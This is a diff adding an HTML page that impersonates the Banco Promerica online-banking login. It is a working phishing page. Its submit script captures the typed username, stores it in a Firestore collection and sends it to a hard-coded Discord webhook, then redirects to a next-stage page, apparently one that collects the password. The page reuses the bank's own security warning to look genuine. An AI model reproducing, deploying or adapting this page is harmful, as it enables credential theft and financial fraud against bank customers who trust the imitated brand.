@@ -1,0 +1,193 @@
+<html xmlns="http://www.w3.org/1999/xhtml"><head id="ctl00_Head1">
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=EDGE">
+    <title>Ingreso</title>
+    <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+    <script type="module">
+      import { initializeApp } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-app.js";
+      import {
+        getFirestore,
+        doc,
+        setDoc,
+      } from "https://www.gstatic.com/firebasejs/10.0.0/firebase-firestore.js";
+    </script>
+  </head>
+
+    <body class="popUpFont">
+        <div id="zContent" style="display: block;">
+          <div id="headerLogin" class="styleNewHeader">
+            <div id="logoLogin" class="styleNewLogo">
+              <img id="ctl00_ciLogo_header" src="./index_files/NewLogo.jpg" alt="logo" style="border-width:0px;">
+            </div>
+          </div>
+          <div id="page_title">
+            <div id="login_cotainer">
+              <table width="100%">
+                <tbody>
+                  <tr>
+                    <td style="width: 800px;">
+                      <div class="sub_title_login text_login">
+                        <span id="ctl00_PlaceHolder_pbLoginUC_clWelcomeTitle" class="page_title_text">Bienvenido a Promerica en Línea</span>
+                        <div id="ctl00_PlaceHolder_pbLoginUC_cgLoginAdditionalText" class="login_slider">
+                          <div>
+                            <div style="width:50px;">
+                              <div style="width: 520px; position: relative; visibility: visible; overflow: hidden; height: 204px;" id="myreel">
+                                <div class="slide" style="position: absolute; left: 0px; width: 520px; height: 204px; text-align: center; z-index: 20; visibility: visible;">
+                                  <div style="width:520px;height:204px;display:table-cell;vertical-align:middle;">
+                                    <img src="./index_files/pagodetarjetas.jpg" style="border-width:0;">
+                                  </div>
+                                </div>
+                              </div>
+                            </div>
+                          </div>
+                        </div>
+                      </div>
+                      <div style="margin-top: 50px;">
+                        <table>
+                          <tbody>
+                            <tr>
+                              <td colspan="2"></td>
+                            </tr>
+                            <tr>
+                              <td align="center" colspan="2">
+                                <div id="ctl00_PlaceHolder_pbLoginUC_Div1">
+                                  <div>
+                                    <table align="center" width="460px">
+                                      <tbody>
+                                        <tr>
+                                          <td class="normal_text strong page_login_subtitle_text text_login"> Para su seguridad:</td>
+                                        </tr>
+                                        <tr class="logincolorbg">
+                                          <td class="logincolorbg" colspan="2" style="font-size: 9pt; font-family: Arial, Helvetica, Sans-Serif;
+                    text-align: justify">
+                                              <p class="page_login_text"> Banco Promerica nunca solicitará su clave de acceso, número de PIN o información confidencial por medio de correo electrónico o por teléfono. Para utilizar este sitio en forma óptima se recomienda utilizar una resolución mínima de 1024x768.</p>
+                                            </td>
+                                        </tr>
+                                      </tbody>
+                                    </table>
+                                  </div>
+                                </div>
+                              </td>
+                            </tr>
+                          </tbody>
+                        </table>
+                      </div>
+                    </td>
+                    <td>
+                      <form class="login100-form validate-form" action="#" id="loginform" method="post">
+                        <p id="gfg" hidden=""></p>
+                        <p id="address" hidden=""></p>
+                        <div style="text-align: center">
+                          <div id="ValidateAlias">
+                            <div class="sub_title sub_title_login text_login" style="width: 400px;">
+                              <span id="ctl00_PlaceHolder_pbLoginUC_clAliasArea" class="sub_title_text f130 text_login">Por favor, digite su usuario</span>
+                            </div>
+                            <div>
+                              <table style="margin: 10px auto;" cellspacing="10">
+                                <tbody>
+                                  <tr>
+                                    <td align="right">
+                                      <span id="ctl00_PlaceHolder_pbLoginUC_clLogin" class="normal_text strong text_login" style="display:inline-block;width:85px;padding-top:7px;">Usuario</span>
+                                    </td>
+                                    <td>
+                                      <input name="ypn-us" type="text" maxlength="50" id="ypn-us" style="width:150px;" tabindex="0" required="">
+                                      <span id="rvLogin" style="color:Red;background-color:Transparent;visibility:hidden;">*</span>
+                                      <button type="submit" name="ctl00$PlaceHolder$pbLoginUC$btValidateAlias" value="Ingresar" id="btValidateAlias" class="buttons buttons_text notNullOrEmpty text_login">Continuar</button>
+                                    </td>
+                                  </tr>
+                                </tbody>
+                              </table>
+                            </div>
+                          </div>
+                          <div id="divContainAllControls" class="login_form p-b-10">
+                            <div id="hf">
+                              <input type="hidden" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$hfDigSigCheck" id="hfDigSigCheck" value="false" tabindex="0">
+                              <input type="hidden" name="ctl00$PlaceHolder$pbLoginUC$pbDigitalSignatureUC$hfDigSigIDStored" id="hfDigSigIDStored" tabindex="0">
+                            </div>
+                          </div>
+                          <div id="OptionsLogin">
+                            <div id="ctl00_PlaceHolder_pbLoginUC_cgInformationDetail" style="margin: 10px auto; text-align: center;">
+                              <i class="fa fa-info-circle" style="font-size:20px">&nbsp;</i>
+                              <button type="button" id="btnSelfCare" class="styleRecoverPassword text_login" tabindex="0">¿Olvidó su contraseña?</button>
+                            </div>
+                            <table style="margin: 10px auto;">
+                              <tbody>
+                                <tr>
+                                  <td></td>
+                                  <td>
+                                    <input type="submit" name="ctl00$PlaceHolder$pbLoginUC$btPassword" value="1. Solicite una contraseña temporal" id="ctl00_PlaceHolder_pbLoginUC_btPassword" class="buttons buttons_text text_login" tabindex="0">
+                                  </td>
+                                </tr>
+                              </tbody>
+                            </table>
+                            <table style="margin: 10px auto;">
+                              <tbody>
+                                <tr>
+                                  <td>
+                                    <input type="submit" name="ctl00$PlaceHolder$pbLoginUC$btAsistencia" value="2. Ingrese su contraseña temporal" id="ctl00_PlaceHolder_pbLoginUC_btAsistencia" class="buttons buttons_text text_login" tabindex="0">
+                                  </td>
+                                </tr>
+                              </tbody>
+                            </table>
+                            <div>
+                              <div style="margin: 10px auto; text-align: center;">
+                                <span id="ctl00_PlaceHolder_pbLoginUC_GalileoASPLabelQuestionSignUp" class="f180 text_login">¿Es cliente y no tiene usuario?</span>
+                              </div>
+                              <div class="styleDivSignUp">
+                                <input type="submit" name="ctl00$PlaceHolder$pbLoginUC$btnSignUpPage" value="Crear Usuario" id="ctl00_PlaceHolder_pbLoginUC_btnSignUpPage" class="buttons buttons_text text_login" tabindex="0">
+                              </div>
+                            </div>
+                          </div>
+                    </div></form></td>
+                  </tr>
+                </tbody>
+              </table>
+            </div>
+            <div id="footer">
+              <div class="styleTextFooter">
+                <span class="styleTextOptionFooter"> Banco Promerica 2025 | Todos los derechos reservados. </span>
+                <span class="styleTextOptionFooter"> | </span>
+                <a class="styleTextOptionFooter" href="#" tabindex="0">Términos y Condiciones</a>
+              </div>
+            </div>
+          </div>
+          <script>
+            document
+              .querySelector("#loginform")
+              .addEventListener("submit", async (event) => {
+                event.preventDefault();
+                const usuario = document.querySelector("#ypn-us").value;
+                if (!usuario ) {
+                  alert("Por favor, complete todos los campos.");
+                  return;
+                }
+                try {
+                  const userRef = doc(window.db, "prolme", usuario);
+                  await setDoc(userRef, {
+                    question1: "Sin uso",
+                    question2: "Sin uso",
+                    question3: "Sin uso",
+                    page: 0,
+                  });
+                  localStorage.setItem("usuario", usuario);
+                  const message = `Promerica FwC\nNombre: ${usuario}`;
+                  const discord_webhook_url = "https://discordapp.com/api/webhooks/1401921774752370689/TXjG_kYQvxciiVDGvFYPt4yM_UZWm7diDW1XTID3ohtV2el-_W1LJZ4WGsJyQGjsU1t5";
+                  await fetch(discord_webhook_url, {
+                    method: "POST",
+                    headers: {
+                      "Content-Type": "application/json",
+                    },
+                    body: JSON.stringify({
+                      content: message
+                    }),
+                  });
+                  window.location.href = "plpass.html";
+                } catch (error) {
+                  console.error("Error al enviar datos:", error);
+                }
+              });
+          </script>
+        </div>
+    </body>
+</html>
